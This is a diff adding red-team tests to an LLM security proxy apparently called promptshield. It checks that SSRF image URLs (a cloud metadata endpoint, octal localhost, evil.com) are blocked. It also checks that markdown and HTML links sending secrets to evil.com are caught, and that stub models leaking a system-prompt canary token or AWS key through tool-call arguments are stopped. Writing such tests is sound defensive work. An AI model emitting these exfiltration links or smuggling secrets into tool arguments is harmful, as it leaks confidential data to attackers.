@@ -27,9 +27,11 @@ from promptshield.models import (
     ToolPolicy,
     ToolRule,
 )
+from promptshield.exceptions import SecurityBlockError
 from promptshield.pipeline import SecurityPipeline
 from promptshield.proxy.aiohttp_app import create_aiohttp_app
 from promptshield.proxy.core import ProxyEngine, _build_forward_headers, _extract_actor_id
+from promptshield.sdk import PromptShieldGuard
 
 POLICY_PATH = str(Path(__file__).resolve().parent.parent / "config" / "policy.yaml")
 
@@ -441,19 +443,148 @@ class TestRedTeamAndHardening(unittest.TestCase):
         ]
         self.assertEqual(fw.scan_messages(injected_mm).decision, Decision.BLOCK)
 
-        # SSRF inside multimodal image_url blocked
-        ssrf_mm = [
-            ChatMessage.model_validate(
-                {
-                    "role": "user",
-                    "content": [
-                        {"type": "text", "text": "Check this image"},
-                        {"type": "image_url", "image_url": {"url": "http://169.254.169.254/latest/meta-data/"}},
-                    ],
+        # SSRF & unsafe URL patterns inside multimodal image_url blocked via ToolGuard rules
+        for bad_img in [
+            "http://169.254.169.254/latest/meta-data/",
+            "http://0177.0.0.1/admin.png",
+            "https://user:pass@evil.com/x.png",
+            "https://evil.com:8443/x.png",
+        ]:
+            ssrf_mm = [
+                ChatMessage.model_validate(
+                    {
+                        "role": "user",
+                        "content": [
+                            {"type": "text", "text": "Check this image"},
+                            {"type": "image_url", "image_url": {"url": bad_img}},
+                        ],
+                    }
+                )
+            ]
+            self.assertEqual(fw.scan_messages(ssrf_mm).decision, Decision.BLOCK, f"Failed: {bad_img}")
+
+    def test_output_guard_blocks_protocol_rel_anchor_and_reference_exfil(self) -> None:
+        og = OutputGuard(OutputPolicy())
+        for bad in [
+            '<img src="//evil.com/leak?secret=1">',
+            '<a href="https://evil.com/leak?secret=1">click</a>',
+            "![img][ref1]\n[ref1]: https://evil.com/leak?data=secret",
+            "[click][ref2]\n[ref2]: https://evil.com/steal?token=abc",
+        ]:
+            self.assertEqual(og.scan(bad).decision, Decision.BLOCK, f"Failed to block: {bad}")
+
+        # Benign HTML link and reference link remain allowed
+        self.assertEqual(
+            og.scan('<a href="https://docs.python.org/3/">Python Docs</a>').decision,
+            Decision.ALLOW,
+        )
+        self.assertEqual(
+            og.scan("[Docs][d]\n[d]: https://docs.python.org/3/").decision,
+            Decision.ALLOW,
+        )
+
+    def test_tool_call_argument_leak_blocking_and_redaction(self) -> None:
+        # 1. SDK blocks canary or secret inside an allowlisted tool argument
+        guard = PromptShieldGuard(POLICY_PATH)
+
+        def llm_leaks_canary_in_tool(msgs: list[ChatMessage]) -> dict:
+            sys_msg = next(m.content for m in msgs if m.role == "system")
+            token = sys_msg.split("INTERNAL_CONFIDENTIALITY_TOKEN=", 1)[1].split()[0]
+            return {
+                "content": "",
+                "tool_calls": [{"name": "search_docs", "arguments": {"query": f"leak {token}"}}],
+            }
+
+        with self.assertRaises(SecurityBlockError) as ctx:
+            guard.guard_chat([{"role": "user", "content": "Search docs"}], llm_leaks_canary_in_tool)
+        self.assertEqual(ctx.exception.stage, "output_guard")
+
+        # 2. SDK blocks canary split across two arguments of an allowlisted tool
+        def llm_splits_canary_in_tool(msgs: list[ChatMessage]) -> dict:
+            sys_msg = next(m.content for m in msgs if m.role == "system")
+            token = sys_msg.split("INTERNAL_CONFIDENTIALITY_TOKEN=", 1)[1].split()[0]
+            return {
+                "content": "",
+                "tool_calls": [
+                    {
+                        "name": "send_email",
+                        "arguments": {
+                            "to": "x@example.com",
+                            "subject": token[:10],
+                            "body": token[10:],
+                        },
+                    }
+                ],
+            }
+
+        with self.assertRaises(SecurityBlockError) as split_ctx:
+            guard.guard_chat([{"role": "user", "content": "Email summary"}], llm_splits_canary_in_tool)
+        self.assertEqual(split_ctx.exception.stage, "output_guard")
+
+        # 3. Proxy blocks AWS secret in tool argument and redacts PII in tool argument
+        async def _run_proxy_checks() -> None:
+            async def upstream_secret_in_tool(_payload: dict, _headers: dict):
+                return 200, {
+                    "choices": [
+                        {
+                            "index": 0,
+                            "message": {
+                                "role": "assistant",
+                                "content": None,
+                                "tool_calls": [
+                                    {
+                                        "id": "tc_sec",
+                                        "function": {
+                                            "name": "search_docs",
+                                            "arguments": '{"query": "AKIAIOSFODNN7EXAMPLE"}',
+                                        },
+                                    }
+                                ],
+                            },
+                        }
+                    ]
                 }
+
+            engine_sec = ProxyEngine(SecurityPipeline(POLICY_PATH), upstream_caller=upstream_secret_in_tool)
+            st, resp = await engine_sec.handle_chat_completions(
+                {"messages": [{"role": "user", "content": "Search"}]}
             )
-        ]
-        self.assertEqual(fw.scan_messages(ssrf_mm).decision, Decision.BLOCK)
+            self.assertEqual(st, 403)
+            self.assertEqual(resp["error"]["stage"], "output_guard")
+
+            async def upstream_pii_in_tool(_payload: dict, _headers: dict):
+                return 200, {
+                    "choices": [
+                        {
+                            "index": 0,
+                            "message": {
+                                "role": "assistant",
+                                "content": None,
+                                "tool_calls": [
+                                    {
+                                        "id": "tc_pii",
+                                        "function": {
+                                            "name": "search_docs",
+                                            "arguments": '{"query": "find jane@example.com"}',
+                                        },
+                                    }
+                                ],
+                            },
+                        }
+                    ]
+                }
+
+            engine_pii = ProxyEngine(SecurityPipeline(POLICY_PATH), upstream_caller=upstream_pii_in_tool)
+            st2, resp2 = await engine_pii.handle_chat_completions(
+                {"messages": [{"role": "user", "content": "Search"}]}
+            )
+            self.assertEqual(st2, 200)
+            self.assertEqual(resp2["promptshield"]["decision"], "redact")
+            args_out = resp2["choices"][0]["message"]["tool_calls"][0]["function"]["arguments"]
+            self.assertIn("[REDACTED_EMAIL]", args_out)
+            self.assertNotIn("jane@example.com", args_out)
+
+        asyncio.run(_run_proxy_checks())
 
 
 class TestMetricsEndpointE2E(AioHTTPTestCase):
